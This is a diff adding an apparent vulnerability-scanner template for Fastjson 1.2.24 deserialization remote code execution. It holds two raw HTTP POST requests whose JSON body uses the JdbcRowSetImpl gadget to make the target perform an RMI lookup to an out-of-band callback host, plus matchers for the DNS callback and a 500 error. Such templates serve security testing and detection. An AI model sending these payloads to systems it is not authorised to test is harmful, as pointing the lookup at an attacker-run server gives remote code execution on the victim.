@@ -1,0 +1,30 @@
+id: fastjson-1-2-24-rce
+info:
+  name: Fastjson 1.2.24 - Remote Code Execution
+  severity: critical
+  tags:
+  - fastjson
+  - rce
+  - deserialization
+  - oast
+  - vulhub
+  - vuln
+requests:
+- raw:
+  - "POST / HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\n    \"b\":{\n        \"@type\":\"com.sun.rowset.JdbcRowSetImpl\"\
+    ,\n        \"dataSourceName\":\"rmi://{{interactsh-url}}/Exploit\",\n        \"autoCommit\":true\n    }\n}\n"
+  - "POST / HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\n   \"@type\":\"com.sun.rowset.JdbcRowSetImpl\"\
+    ,\n   \"dataSourceName\":\"rmi://{{interactsh-url}}/Exploit\",\n   \"autoCommit\":true\n}\n"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Internal Server Error
+    - '500'
